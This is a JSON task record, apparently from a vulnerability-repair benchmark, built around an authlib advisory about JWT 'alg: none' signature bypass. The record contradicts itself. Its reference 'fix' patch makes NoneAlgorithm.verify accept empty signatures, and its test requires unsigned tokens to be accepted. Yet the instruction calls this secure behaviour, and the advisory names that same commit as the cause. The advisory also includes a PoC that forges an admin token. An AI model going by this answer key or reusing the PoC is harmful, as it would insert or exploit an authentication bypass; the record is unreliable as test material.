@@ -1,0 +1,176 @@
+{
+  "id": "GHSA-7wc2-qxgw-g8gg",
+  "aliases": [
+    "CVE-2026-28802",
+    "PYSEC-2026-2118"
+  ],
+  "cwes": [
+    "CWE-347"
+  ],
+  "severity": "HIGH",
+  "package": "authlib",
+  "repo": {
+    "owner": "authlib",
+    "name": "authlib",
+    "url": "https://github.com/authlib/authlib"
+  },
+  "base_commit": "21f7f50820f3906cebad308b35c816abf746ec3d",
+  "fix_commit": "a61c2acb807496e67f32051b5f1b1d5ccf8f0a75",
+  "python_requires": ">=3.9",
+  "changed_source_files": [
+    "authlib/jose/rfc7518/jws_algs.py"
+  ],
+  "changed_test_files": [
+    "tests/jose/test_jws.py"
+  ],
+  "source_patch": "diff --git a/authlib/jose/rfc7518/jws_algs.py b/authlib/jose/rfc7518/jws_algs.py\nindex 24b6978..3f97530 100644\n--- a/authlib/jose/rfc7518/jws_algs.py\n+++ b/authlib/jose/rfc7518/jws_algs.py\n@@ -35,7 +35,7 @@ class NoneAlgorithm(JWSAlgorithm):\n         return b\"\"\n \n     def verify(self, msg, sig, key):\n-        return False\n+        return sig == b\"\"\n \n \n class HMACAlgorithm(JWSAlgorithm):\n",
+  "test_patch": "diff --git a/tests/jose/test_jws.py b/tests/jose/test_jws.py\nindex 02596ce..c1e957f 100644\n--- a/tests/jose/test_jws.py\n+++ b/tests/jose/test_jws.py\n@@ -92,9 +92,12 @@ class JWSTest(unittest.TestCase):\n         self.assertRaises(errors.BadSignatureError, jws.deserialize, s, ssh_pub_key)\n \n     def test_compact_none(self):\n-        jws = JsonWebSignature()\n-        s = jws.serialize({\"alg\": \"none\"}, \"hello\", \"\")\n-        self.assertRaises(errors.BadSignatureError, jws.deserialize, s, \"\")\n+        jws = JsonWebSignature(algorithms=[\"none\"])\n+        s = jws.serialize({\"alg\": \"none\"}, \"hello\", None)\n+        data = jws.deserialize(s, None)\n+        header, payload = data[\"header\"], data[\"payload\"]\n+        self.assertEqual(payload, b\"hello\")\n+        self.assertEqual(header[\"alg\"], \"none\")\n \n     def test_flattened_json_jws(self):\n         jws = JsonWebSignature()\n",
+  "summary": "Authlib: Setting `alg: none` and a blank signature appears to bypass signature verification",
+  "era": "post_cutoff",
+  "verified": true,
+  "instruction": "The package `authlib` has a security vulnerability (CWE-347). A regression test describing the required secure behaviour has been added to the repository. Modify the package source so the test passes while keeping existing behaviour intact. Do not edit tests.",
+  "f2p_tests": [
+    "tests.jose.test_jws.JWSTest::test_compact_none"
+  ],
+  "p2p_tests": [
+    "tests.jose.test_jws.JWSTest::test_ES256K_alg",
+    "tests.jose.test_jws.JWSTest::test_ES512_alg",
+    "tests.jose.test_jws.JWSTest::test_bad_signature",
+    "tests.jose.test_jws.JWSTest::test_compact_jws",
+    "tests.jose.test_jws.JWSTest::test_compact_rsa",
+    "tests.jose.test_jws.JWSTest::test_compact_rsa_pss",
+    "tests.jose.test_jws.JWSTest::test_fail_deserialize_json",
+    "tests.jose.test_jws.JWSTest::test_flattened_json_jws",
+    "tests.jose.test_jws.JWSTest::test_function_key",
+    "tests.jose.test_jws.JWSTest::test_invalid_alg",
+    "tests.jose.test_jws.JWSTest::test_invalid_input",
+    "tests.jose.test_jws.JWSTest::test_nested_json_jws",
+    "tests.jose.test_jws.JWSTest::test_not_supported_alg",
+    "tests.jose.test_jws.JWSTest::test_serialize_json_empty_payload",
+    "tests.jose.test_jws.JWSTest::test_validate_header"
+  ],
+  "test_files": [
+    "tests/jose/test_jws.py"
+  ],
+  "python": "3.9",
+  "n_before_pass": 15,
+  "n_after_pass": 16,
+  "stability": {
+    "runs": 3,
+    "f2p_dropped": 0,
+    "p2p_dropped": 0
+  },
+  "pip_freeze": [
+    "backports.asyncio.runner==1.2.0",
+    "certifi==2026.10.23",
+    "cffi==2.0.0",
+    "charset-normalizer==3.5.2",
+    "cryptography==50.0.2",
+    "exceptiongroup==1.3.1",
+    "freezegun==1.5.5",
+    "idna==3.20",
+    "iniconfig==2.1.0",
+    "mock==5.2.0",
+    "nose==1.3.7",
+    "packaging==26.3",
+    "pip==23.0.1",
+    "pluggy==1.6.0",
+    "pycparser==2.23",
+    "Pygments==2.21.0",
+    "pytest==8.4.2",
+    "pytest-asyncio==1.2.0",
+    "pytest-mock==3.15.1",
+    "python-dateutil==3.0.0",
+    "PyYAML==6.0.3",
+    "requests==2.32.5",
+    "requests-mock==1.12.1",
+    "responses==0.26.3",
+    "setuptools==79.0.1",
+    "six==1.17.0",
+    "tomli==2.5.0",
+    "typing_extensions==4.16.0",
+    "tzdata==2026.6",
+    "urllib3==2.6.3",
+    "wheel==0.45.1"
+  ],
+  "reference": {
+    "schema": 1,
+    "advisory": {
+      "id": "GHSA-7wc2-qxgw-g8gg",
+      "summary": "Authlib: Setting `alg: none` and a blank signature appears to bypass signature verification",
+      "details": "### Summary\nAfter upgrading the library from 1.5.2 to 1.6.0 (and the latest 1.6.5) it was noticed that previous tests involving passing a malicious JWT containing alg: none and an empty signature was passing the signature verification step without any changes to the application code when a failure was expected. \n\n### Details\nIt was likely introduced in this commit:\nhttps://github.com/authlib/authlib/commit/a61c2acb807496e67f32051b5f1b1d5ccf8f0a75\n\n### PoC\n```\nfrom authlib.jose import jwt, JsonWebKey\nfrom cryptography.hazmat.primitives.asymmetric import rsa\nfrom cryptography.hazmat.primitives import serialization\nfrom cryptography.hazmat.backends import default_backend\nimport json\nimport base64\n\n\ndef create_jwks():\n    private_key = rsa.generate_private_key(\n        public_exponent=65537, key_size=2048, backend=default_backend()\n    )\n    public_pem = private_key.public_key().public_bytes(\n        encoding=serialization.Encoding.PEM,\n        format=serialization.PublicFormat.SubjectPublicKeyInfo,\n    )\n    jwk = JsonWebKey.import_key(public_pem).as_dict()\n    jwk[\"kid\"] = \"test-key-001\"\n    jwk[\"use\"] = \"sig\"\n    jwk[\"alg\"] = \"RS256\"\n    jwks = {\"keys\": [jwk]}\n    return jwks\n\n\ndef create_forged_token_with_alg_none():\n    forged_header = {\"alg\": \"none\"}\n    forged_payload = {\n        \"sub\": \"user123\",\n        \"role\": \"admin\",\n        \"iat\": 1735603200,\n    }\n\n    header_b64 = base64.urlsafe_b64encode(\n        json.dumps(forged_header).encode(\"utf-8\")\n    ).rstrip(b\"=\")\n\n    payload_b64 = base64.urlsafe_b64encode(\n        json.dumps(forged_payload).encode(\"utf-8\")\n    ).rstrip(b\"=\")\n\n    forged_token = header_b64 + b\".\" + payload_b64 + b\".\"\n    return forged_token\n\n\njwks = create_jwks()\nforged_token = create_forged_token_with_alg_none()\ntry:\n    claims = jwt.decode(forged_token, jwks)\n    print(f\"VULNERABLE: Forged token (alg:none) accepted: role={claims['role']}\")\nexcept Exception as e:\n    print(f\"SECURE: Token rejected - {type(e).__name__}\")\n```\n\nOutput:\n```\npip install -q authlib==1.5.2\npython3 authlib_alg_none_vulnerability.py \nSECURE: Token rejected - BadSignatureError\npip install -q authlib==1.6.5\npython3 authlib_alg_none_vulnerability.py \nVULNERABLE: Forged token (alg:none) accepted: role=admin\n```\n\n### Impact\nUsers of the library are likely not aware that they now need to check the provided headers and disallow `alg: none` usage, it is not obvious from the release notes that any action needs to be taken. As a best-practice, the library should adopt a 'secure by default' stance and default to rejecting it and allow the application to provide an algorithm whitelist.\n\nApplications using this library for authentication or authorization may accept malicious, forged JWTs, leading to:\n- Authentication bypass\n- Privilege escalation\n- Unauthorized access\n- Modification of application data",
+      "aliases": [
+        "CVE-2026-28802",
+        "PYSEC-2026-2118"
+      ],
+      "published": "2026-03-04T20:55:47Z",
+      "modified": "2026-09-10T03:50:38.043438200Z",
+      "severity": "HIGH",
+      "cwe_ids": [
+        "CWE-347"
+      ],
+      "affected": [
+        {
+          "package": "authlib",
+          "ranges": [
+            {
+              "type": "ECOSYSTEM",
+              "events": [
+                {
+                  "introduced": "1.6.5"
+                },
+                {
+                  "fixed": "1.6.7"
+                }
+              ]
+            }
+          ]
+        }
+      ],
+      "references": [
+        {
+          "type": "WEB",
+          "url": "https://github.com/authlib/authlib/security/advisories/GHSA-7wc2-qxgw-g8gg"
+        },
+        {
+          "type": "ADVISORY",
+          "url": "https://nvd.nist.gov/vuln/detail/CVE-2026-28802"
+        },
+        {
+          "type": "WEB",
+          "url": "https://github.com/authlib/authlib/commit/a61c2acb807496e67f32051b5f1b1d5ccf8f0a75"
+        },
+        {
+          "type": "WEB",
+          "url": "https://github.com/authlib/authlib/commit/b87c32ed07b8ae7f805873e1c9cafd1016761df7"
+        },
+        {
+          "type": "PACKAGE",
+          "url": "https://github.com/authlib/authlib"
+        }
+      ],
+      "source": "https://api.osv.dev/v1/vulns/GHSA-7wc2-qxgw-g8gg",
+      "related_advisories": [
+        {
+          "id": "PYSEC-2026-2118",
+          "summary": "",
+          "details": "Authlib is a Python library which builds OAuth and OpenID Connect servers. From version 1.6.5 to before version 1.6.7, previous tests involving passing a malicious JWT containing alg: none and an empty signature was passing the signature verification step without any changes to the application code when a failure was expected.. This issue has been patched in version 1.6.7.",
+          "source": "https://api.osv.dev/v1/vulns/PYSEC-2026-2118"
+        }
+      ],
+      "status": "ok"
+    },
+    "fix_commit": {
+      "status": "ok",
+      "sha": "a61c2acb807496e67f32051b5f1b1d5ccf8f0a75",
+      "authored_at": "2025-04-20T11:49:11+02:00",
+      "committed_at": "2025-04-23T08:57:25+02:00",
+      "message": "feat: support for the JWS 'none' alg\n\nbackport of https://github.com/authlib/joserfc/pull/44",
+      "url": "https://github.com/authlib/authlib/commit/a61c2acb807496e67f32051b5f1b1d5ccf8f0a75"
+    },
+    "pull_requests": [],
+    "pull_requests_status": "ok",
+    "enriched_at": "2026-11-13T14:49:59+00:00",
+    "note": "Human-written context from OSV and the project's git history. Answer-bearing: never include in model prompts."
+  }
+}
